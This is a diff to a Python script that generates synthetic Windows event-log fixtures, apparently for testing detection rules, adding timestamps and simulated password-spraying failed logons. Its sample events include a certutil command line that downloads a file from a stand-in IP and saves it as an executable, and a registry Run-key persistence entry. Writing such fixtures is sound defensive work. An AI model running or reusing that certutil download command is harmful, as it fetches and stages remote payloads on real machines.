@@ -9,6 +9,7 @@ E = []
 
 def ev(**kw: object) -> None:
     kw.setdefault("Computer", "WS-0142.corp.example")
+    kw.setdefault("TimeCreated", kw.get("UtcTime"))  # System/TimeCreated, UTC
     kw["RecordId"] = len(E) + 1
     E.append(kw)
 
@@ -128,20 +129,37 @@ ev(
 ev(
     Channel="Security",
     EventID=4688,
+    TimeCreated="2026-12-01 08:15:02.640",
     NewProcessName="C:\\Windows\\System32\\certutil.exe",
     CommandLine="certutil.exe -urlcache -split -f http://198.51.100.7/a.txt C:\\Users\\Public\\a.exe",
     ParentProcessName="C:\\Windows\\System32\\cmd.exe",
     SubjectUserName="j.doe",
 )
-ev(Channel="Security", EventID=4624, TargetUserName="j.doe", LogonType=3, IpAddress="10.20.4.17")
+ev(Channel="Security", EventID=4624, TimeCreated="2026-12-01 08:00:41.300", TargetUserName="j.doe", LogonType=3, IpAddress="10.20.4.17")
 # A Sysmon event with EventID 13 but from another channel: must not match registry rules.
 ev(
     Channel="Application",
     EventID=13,
+    TimeCreated="2026-12-01 08:04:00.000",
     Image="C:\\Windows\\System32\\reg.exe",
     TargetObject="HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\X",
     Details="C:\\Users\\Public\\x.exe",
 )
+
+# Failed logons (Security 4625). From 10.20.4.99, four different accounts within three
+# minutes (plus a machine account, which the example rule ignores): password spraying.
+for t, user in [
+    ("09:40:02.120", "j.doe"),
+    ("09:40:05.410", "a.smith"),
+    ("09:40:09.003", "b.jones"),
+    ("09:40:11.500", "WS-0142$"),
+    ("09:41:40.250", "c.lee"),
+    ("09:42:15.000", "j.doe"),
+]:
+    ev(Channel="Security", EventID=4625, TimeCreated=f"2026-12-01 {t}", TargetUserName=user, LogonType=3, IpAddress="10.20.4.99")
+# From 10.20.4.17, one user mistyping their password three times.
+for t in ("08:59:10.000", "08:59:20.000", "08:59:31.000"):
+    ev(Channel="Security", EventID=4625, TimeCreated=f"2026-12-01 {t}", TargetUserName="j.doe", LogonType=3, IpAddress="10.20.4.17")
 
 out = Path(__file__).with_name("events.jsonl")
 out.write_text("".join(json.dumps(e, ensure_ascii=False) + "\n" for e in E), encoding="utf-8")
